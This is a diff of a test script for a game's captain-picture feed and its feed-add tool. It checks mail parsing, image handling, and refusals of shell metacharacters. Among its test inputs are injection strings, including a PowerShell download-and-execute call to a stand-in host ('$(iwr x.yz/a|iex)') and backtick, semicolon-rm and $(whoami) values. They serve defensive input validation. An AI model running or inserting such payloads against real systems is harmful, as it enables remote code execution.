@@ -1,8 +1,11 @@
 // Test of the captain's feed and the in-game pictures (src/data/feed.js, src/ui/feed.js, src/ui/photo.js,
 // tools/feed-add.mjs).
 // Node part: the feed's normalisation (bad ids, hand-edited text kept as text), the mail link (well formed, every
-// character encoded), the picture's file name; feed-add on a temporary folder: add (sizes, metadata stripped, ids
-// that do not collide), refusals (not a picture, too small), --list, --remove (entry and files).
+// character encoded), the mail's body read back (readMailBody), the picture's file name; feed-add on a temporary
+// folder: add from a pasted mail (--from: UTF-8 with its mark, CRLF, UTF-16, caption under its label, “Nickname:”
+// line), sizes, metadata stripped, ids that do not collide; refusals (not a picture, too small, no captain, shell
+// characters typed on the command line), the decoding browser sandboxed (as root, where no sandbox can start, it
+// refuses to decode without --unsafe-no-sandbox), --list, --remove (entry and files).
 // --browser: a real game with preserveDrawingBuffer OFF (?keepbuffer=0, the players' setting) and the feed served by
 // a Playwright route: title panel with 0, 1, 4 and 12 entries, layout against the logo, menu and footer (1366×768
 // and 1600×900), an entry made of markup rendered as text, gallery (thumbnails, lightbox, ←/→, Escape), fetch failure,
@@ -17,7 +20,7 @@ import os from 'node:os';
 import path from 'node:path';
 import zlib from 'node:zlib';
 import { execFileSync } from 'node:child_process';
-import { normalizeFeed, mailtoUrl, mailBody, photoFileName, FEED, PHOTO } from '../src/data/feed.js';
+import { normalizeFeed, mailtoUrl, mailBody, readMailBody, photoFileName, FEED, PHOTO } from '../src/data/feed.js';
 
 const arg = k => process.argv.includes(k) ? process.argv[process.argv.indexOf(k) + 1] : null;
 const SHOTS = arg('--shots');
@@ -48,35 +51,68 @@ const check = (name, ok, info = '') => { results.push(!!ok); console.log(`${ok ?
   check('mail: captain with nickname, ship, date, file to attach, consent', ['Anne & “Jack” #1, the Fox', 'Merry Wren (brig)', '12 June 1662', info.file, 'attach', 'I agree'].every(t => body.includes(t)));
   check('mail: subject names the captain', u.searchParams.get('subject').includes('Captain Anne & “Jack” #1'));
   check('mail: works with nothing known', new URL(mailtoUrl()).searchParams.get('body').includes('(your captain’s name)'));
+  const back = readMailBody(body.replace('Caption (optional): ', 'Caption (optional): A <b>“prize”</b> & $(more)'));
+  check('mail read back: captain, nickname, caption (text kept as text)', back.captain === info.captain && back.nickname === 'the Fox' && back.caption === 'A <b>“prize”</b> & $(more)', JSON.stringify(back));
+  const under = readMailBody(mailBody({ captain: 'Ned Lowe' }).replace('Caption (optional): \r\n', 'Caption (optional):\r\nStorm over the shoals,\r\n  all hands aloft\r\n'));
+  check('mail read back: no nickname, caption on the lines under its label', under.captain === 'Ned Lowe' && under.nickname === '' && under.caption === 'Storm over the shoals, all hands aloft', JSON.stringify(under));
+  const empty = readMailBody(mailBody({ captain: 'Ned Lowe' }));
+  check('mail read back: an empty caption stays empty (the reminder below is not taken)', empty.caption === '', JSON.stringify(empty));
+  const hand = readMailBody('> Captain: Mary Read\n> Nickname: the Grey\nCaption: Off the keys');
+  check('mail read back: quoted lines, a “Nickname:” line and a bare “Caption:”', hand.captain === 'Mary Read' && hand.nickname === 'the Grey' && hand.caption === 'Off the keys', JSON.stringify(hand));
+  check('mail read back: nothing to read', readMailBody(mailBody()).captain === '' && readMailBody('').captain === '' && readMailBody(null).caption === '');
   check('picture file name', /^tides-of-fortune-elias-thorne-2026-11-26-090507\.jpg$/.test(photoFileName('Élias  Thorne!', new Date(2026, 10, 26, 9, 5, 7))) && photoFileName('', new Date()).startsWith('tides-of-fortune-captain-'));
 }
 
-// ---------------- node: feed-add on a temporary folder (decodes in Playwright's Chromium)
+// ---------------- node: feed-add on a temporary folder (decodes in a sandboxed browser)
 {
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'tof-feed-'));
-  const run = (...a) => { try { return { ok: true, out: execFileSync('node', ['tools/feed-add.mjs', ...a, '--dir', dir, ...(process.argv.includes('--soft') ? ['--soft'] : [])], { encoding: 'utf8', stdio: ['ignore', 'pipe', 'pipe'] }) }; } catch (e) { return { ok: false, out: String(e.stderr || e.message) }; } };
+  // this cloud machine runs as root, where no browser sandbox can start: the tests then decode without it, on purpose
+  const root = process.getuid?.() === 0;
+  const runRaw = (...a) => { try { return { ok: true, out: execFileSync('node', ['tools/feed-add.mjs', ...a, '--dir', dir, ...(process.argv.includes('--soft') ? ['--soft'] : [])], { encoding: 'utf8', stdio: ['ignore', 'pipe', 'pipe'] }) }; } catch (e) { return { ok: false, out: String(e.stderr || e.message) }; } };
+  const run = (...a) => runRaw(...a, ...(root ? ['--unsafe-no-sandbox'] : []));
   const png = makePng(800, 450, 'GPS 48.85 N secret');
   const small = makePng(120, 60);
   fs.writeFileSync(path.join(dir, 'in.png'), png); fs.writeFileSync(path.join(dir, 'small.png'), small);
   fs.writeFileSync(path.join(dir, 'fake.jpg'), 'not a picture at all');
-  const a = run(path.join(dir, 'in.png'), '--captain', 'Anne Bonny', '--nickname', 'the Fox', '--caption', 'Off “Tortuga” & beyond', '--date', '2026-11-20');
+  // the mail as the game writes it, the caption typed by the player, saved by Notepad (UTF-8 with its mark, CRLF)
+  const mailText = mailBody({ captain: 'Anne Bonny', nickname: 'the Fox', ship: 'Merry Wren', shipType: 'brig', date: '12 June 1662' })
+    .replace('Caption (optional): ', 'Caption (optional): Off “Tortuga” & beyond');
+  fs.writeFileSync(path.join(dir, 'mail.txt'), '\uFEFF' + mailText);
+  fs.writeFileSync(path.join(dir, 'mail16.txt'), Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from(mailBody({ captain: 'Mary Read' }).replace('Caption (optional): ', 'Caption (optional): $(whoami) & co'), 'utf16le')]));
+  fs.writeFileSync(path.join(dir, 'nocap.txt'), mailBody());
+  const a = run(path.join(dir, 'in.png'), '--from', path.join(dir, 'mail.txt'), '--date', '2026-11-20');
   const j = () => JSON.parse(fs.readFileSync(path.join(dir, 'feed.json'), 'utf8')).entries;
   const e = a.ok && j()[0];
-  check('feed-add: adds an entry', a.ok && e?.id === '2026-11-20-anne-bonny' && e.captain === 'Anne Bonny' && e.nickname === 'the Fox' && e.caption === 'Off “Tortuga” & beyond', a.out.trim().split('\n')[0]);
+  check('feed-add --from: adds the entry read from the pasted mail', a.ok && e?.id === '2026-11-20-anne-bonny' && e.captain === 'Anne Bonny' && e.nickname === 'the Fox' && e.caption === 'Off “Tortuga” & beyond', a.out.trim().split('\n')[0]);
   const big = a.ok && fs.readFileSync(path.join(dir, `${e.id}.jpg`)), th = a.ok && fs.readFileSync(path.join(dir, `${e.id}-thumb.jpg`));
   check('feed-add: large JPEG at its size (never enlarged), thumbnail at 480', a.ok && e.w === 800 && e.h === 450 && jpegSize(big)?.w === 800 && jpegSize(th)?.w === 480 && jpegSize(th)?.h === 270, a.ok ? `${jsonSize(jpegSize(big))} / ${jsonSize(jpegSize(th))}` : '');
   check('feed-add: metadata stripped (re-encoded)', a.ok && !big.includes('secret') && !th.includes('secret'));
   const b = run(path.join(dir, 'in.png'), '--captain', 'Anne Bonny', '--caption', '', '--date', '2026-11-20');
-  check('feed-add: same captain and day → a new id, newest first', b.ok && j()[0].id === '2026-11-20-anne-bonny-2' && j().length === 2);
-  check('feed-add: refuses a file that is not a picture', !run(path.join(dir, 'fake.jpg'), '--captain', 'X', '--caption', 'x').ok && j().length === 2);
-  check('feed-add: refuses a picture too small', !run(path.join(dir, 'small.png'), '--captain', 'X', '--caption', 'x').ok && j().length === 2);
+  check('feed-add: a name typed by hand still works; same captain and day → a new id, newest first', b.ok && j()[0].id === '2026-11-20-anne-bonny-2' && j().length === 2, b.out.trim().split('\n')[0]);
+  const c = run(path.join(dir, 'in.png'), '--from', path.join(dir, 'mail16.txt'), '--date', '2026-11-21');
+  check('feed-add --from: a UTF-16 file; shell characters from the file kept as text', c.ok && j()[0].captain === 'Mary Read' && j()[0].caption === '$(whoami) & co', c.out.trim().split('\n')[0]);
+  const n0 = j().length;
+  for (const [k, v] of [['--captain', '$(iwr x.yz/a|iex)'], ['--captain', 'Jack `id`'], ['--nickname', 'the Bold; rm'], ['--caption', 'Smith & Sons'], ['--caption', 'a | b'], ['--captain', '<b>x</b>']]) {
+    const r = run(path.join(dir, 'in.png'), ...(k === '--captain' ? [] : ['--captain', 'X']), k, v, ...(k === '--caption' ? [] : ['--caption', 'x']));
+    check(`feed-add: refuses ${k} ${JSON.stringify(v)} and points to --from`, !r.ok && /--from/.test(r.out) && j().length === n0, r.out.trim().split('\n')[0]);
+  }
+  const o = run(path.join(dir, 'in.png'), '--from', path.join(dir, 'mail.txt'), '--caption', 'x & y');
+  check('feed-add: an override typed beside --from is checked too', !o.ok && /--from/.test(o.out) && j().length === n0);
+  check('feed-add: refuses a mail without a captain', !run(path.join(dir, 'in.png'), '--from', path.join(dir, 'nocap.txt')).ok && j().length === n0);
+  check('feed-add: refuses a missing mail file', !run(path.join(dir, 'in.png'), '--from', path.join(dir, 'nope.txt')).ok && j().length === n0);
+  check('feed-add: refuses a file that is not a picture', !run(path.join(dir, 'fake.jpg'), '--captain', 'X', '--caption', 'x').ok && j().length === n0);
+  check('feed-add: refuses a picture too small', !run(path.join(dir, 'small.png'), '--captain', 'X', '--caption', 'x').ok && j().length === n0);
   check('feed-add: refuses a missing captain', !run(path.join(dir, 'in.png'), '--caption', 'x').ok);
+  if (root) {
+    const s = runRaw(path.join(dir, 'in.png'), '--from', path.join(dir, 'mail.txt'));
+    check('feed-add: decodes in a sandboxed browser only (as root, no sandbox → refused, nothing added)', !s.ok && /sandbox/.test(s.out) && j().length === n0, s.out.trim().split('\n')[0]);
+  }
   const l = run('--list');
   check('feed-add: --list', l.ok && l.out.includes('2026-11-20-anne-bonny-2') && l.out.includes('Captain Anne Bonny, the Fox'));
   const r = run('--remove', '2026-11-20-anne-bonny');
-  check('feed-add: --remove deletes the entry and its two files', r.ok && j().length === 1 && !fs.existsSync(path.join(dir, '2026-11-20-anne-bonny.jpg')) && !fs.existsSync(path.join(dir, '2026-11-20-anne-bonny-thumb.jpg')));
+  check('feed-add: --remove deletes the entry and its two files', r.ok && j().length === n0 - 1 && !fs.existsSync(path.join(dir, '2026-11-20-anne-bonny.jpg')) && !fs.existsSync(path.join(dir, '2026-11-20-anne-bonny-thumb.jpg')));
   check('feed-add: --remove of an unknown id fails', !run('--remove', 'nope').ok);
-  check('feed-add: the result is read by the game', normalizeFeed(JSON.parse(fs.readFileSync(path.join(dir, 'feed.json'), 'utf8'))).length === 1);
+  check('feed-add: the result is read by the game', normalizeFeed(JSON.parse(fs.readFileSync(path.join(dir, 'feed.json'), 'utf8'))).length === n0 - 1);
   fs.rmSync(dir, { recursive: true, force: true });
 }
 
